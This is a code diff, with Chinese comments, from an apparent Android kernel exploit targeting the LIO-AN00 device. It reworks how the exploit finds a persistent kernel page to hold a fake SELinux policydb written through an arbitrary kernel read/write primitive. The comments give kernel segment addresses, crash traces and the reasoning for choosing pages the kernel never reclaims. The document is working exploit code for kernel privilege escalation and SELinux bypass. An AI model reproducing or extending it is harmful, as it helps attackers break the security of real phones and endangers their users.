@@ -35,32 +35,41 @@ static int scr_page_ok(struct hvc_rw *h, uintptr_t va) {
   return 1;
 }
 
+/* ------------------------------------------------------------------------
+ * LIO-AN00 永久 scratch 页（2026-12-02）
+ *
+ * 之前 LIO 上把 .bss 选页整个禁用，fake policydb 只能落在 payload 页
+ * （hvc3_fake_policydb 里的 page_base+0x2500）。那块页只靠用户进程 hold，
+ * exploit 进程一退出（或 adbd 进程组被 USB 重配/stop 杀掉）就回到 buddy，
+ * 内核复用后 selinux_state.policy 指向垃圾 —— 实测崩点就是
+ *   symtab_search+0x60 <- string_to_context_struct <- security_context_to_sid
+ *   security_compute_av+0xb4  ->  hungtask panic  ->  fiq Watchdog 重启
+ * 这与 selinux_spoof.h 开头记录的 "symtab_search UAF after the keeper died"
+ * 完全一致。
+ *
+ * 本机型的分段边界（vmlinux_an00.elf / all_syms.txt）：
+ *   __bss_start = 0x13c7f808   __bss_stop = 0x142eff58
+ *   init_pg_dir = 0x142f0000   init_pg_end = 0x142f3000   _end = 0x14300000
+ * 于是 0x142f3000..0x14300000 这 13 页落在「boot 页表之后、内核镜像
+ * 结束(_end)之前」，不属于任何符号。对 kernel_an00_Image 的离线扫描：
+ *   - 593144 条 adrp 指令里没有任何一条指向该区间（放宽到 ±1 页也没有）
+ *   - 镜像里没有任何 8 字节指针指向该区间
+ *   - 该区间在镜像里全 0
+ * 并且 [_text, _end) 由 memblock 保留，不会被 buddy 回收 —— 所以写进去的
+ * fake policydb 不会再被复用，这才是真正意义上的「永久」页。
+ *
+ * 运行时依然逐页自检：读两次全 0（间隔 0.5s）→ 写 magic → 0.3s 后读回，
+ * 任何一步不符就换下一页；13 页全失败才退回 payload 页（会 UAF，仅兜底）。
+ * ------------------------------------------------------------------------ */
 uintptr_t hvc3_scratch(int fd) {
   if (g_pdb_scratch)
     return g_pdb_scratch;
-  /* LIO 修正（2026-11-29）：.bss 选页不可靠 —— 未初始化的活对象
-   * （如 hkip 位图 0x42b0000，boot 初期读为零）会被误判 padding，
-   * 写入后内核使用该对象即随机 panic（实测 fk3 后 hvc3 node 写入
-   * 随机点崩；SVC_PERM=0 全流程稳定佐证）。改为返回 0 让调用方走
-   * payload 页 fallback（exp64 hold + stability keeper 保持）。 */
-  (void)fd;
-  pr_warning("hvc3: .bss scratch disabled on LIO -> payload page route\n");
-  return 0;
   struct hvc_rw h = {.fd = fd, .blk = (uintptr_t)~0ULL};
-  /* Preferred scratch: .bss pages that are alignment PADDING between two
-   * adrp-referenced objects (both neighbour pages referenced, this one not).
-   * Offline scan of the shipped image: a page with no adrp target can still
-   * lie INSIDE a large multi-page object (the old pick 0x42ed000 sat inside
-   * the object based at 0x42e8000 and was overwritten by lazy kernel init at
-   * ~310s -> security_compute_av NULL deref).  Isolated padding pages belong
-   * to no object, so the kernel never writes them.  Highest first. */
-  /* LIO 修正：WLZ 的 0x42dxxxx 首选页是 WLZ 的 .bss padding 偏移；
-   * readelf 验证 LIO 的 .bss 从 0x145d2e5c 开始，这些偏移落在 LIO 的
-   * .data 区域，写入会破坏 .data 对象（fk3 后 hvc3 在 node 写入随机点
-   * panic 的根源；SVC_PERM=0 全流程稳定佐证）。禁用首选，直接走
-   * .bss 尾扫 fallback（0x43d2e5c..0x45d2e5c 区域，真 .bss padding）。 */
+  /* 从低到高试；都在 init_pg_end.._end 之间，互相独立。 */
   static const uintptr_t scr_prefer[] = {
-      /* empty on LIO */
+      0x42f3000, 0x42f4000, 0x42f5000, 0x42f6000, 0x42f7000, 0x42f8000,
+      0x42f9000, 0x42fa000, 0x42fb000, 0x42fc000, 0x42fd000, 0x42fe000,
+      0x42ff000,
   };
   for (size_t i = 0; i < sizeof(scr_prefer) / sizeof(scr_prefer[0]); i++) {
     uintptr_t va = canon_addr(KIMAGE_TEXT_BASE + scr_prefer[i]);
@@ -72,44 +81,16 @@ uintptr_t hvc3_scratch(int fd) {
     uint64_t m = SCR_MAGIC;
     if (hvc_write_at(&h, va + SCR_MAGIC_OFF, &m, sizeof(m)) != 0)
       continue;
+    usleep(300000);
+    uint64_t rb = 0;
+    if (hvc_read64(&h, va + SCR_MAGIC_OFF, &rb) != 0 || rb != SCR_MAGIC)
+      continue;
     g_pdb_scratch = va;
     pr_success("hvc3: persistent scratch=%016llx (kernel .bss padding)\n",
                (unsigned long long)va);
     return va;
   }
-  uintptr_t lo = canon_addr(KIMAGE_TEXT_BASE + DATA_DUMP_LO);
-  /* DATA_DUMP_HI is __bss_stop.  Start with the last page that ends at or
-   * before __bss_stop: the page containing __bss_stop itself may share its
-   * tail with whatever the linker/bootloader placed after the image (writing
-   * there panicked immediately in the first test). */
-  uintptr_t hi = canon_addr(KIMAGE_TEXT_BASE + DATA_DUMP_HI) & ~0xfffULL;
-  if (hi >= lo + 0x1000)
-    hi -= 0x1000;
-  /* Only look at the tail of .bss: highest chance of pure alignment padding,
-   * and we never touch the live selinux_state/avc pages. */
-  if (hi > lo + 0x200000)
-    lo = hi - 0x200000;
-  uintptr_t banned_avc = canon_addr(KIMAGE_TEXT_BASE + SELINUX_AVC_OFF) & ~0xfffULL;
-  uintptr_t banned_state = canon_addr(KIMAGE_TEXT_BASE + SELINUX_STATE_OFF) & ~0xfffULL;
-  for (uintptr_t va = hi; va > lo; va -= 0x1000) {
-    if (va == banned_avc || va == banned_state)
-      continue;
-    if (!scr_page_ok(&h, va))
-      continue;
-    /* A kernel allocation could still touch it later; require it to stay
-     * untouched for 0.5s before claiming it. */
-    usleep(500000);
-    if (!scr_page_ok(&h, va))
-      continue;
-    uint64_t m = SCR_MAGIC;
-    if (hvc_write_at(&h, va + SCR_MAGIC_OFF, &m, sizeof(m)) != 0)
-      continue;
-    g_pdb_scratch = va;
-    pr_success("hvc3: persistent scratch=%016llx (kernel .bss)\n",
-               (unsigned long long)va);
-    return va;
-  }
-  pr_warning("hvc3: no persistent .bss scratch; held pages stay (UNSAFE)\n");
+  pr_warning("hvc3: no persistent .bss scratch -> payload page (UNSAFE)\n");
   return 0;
 }
 
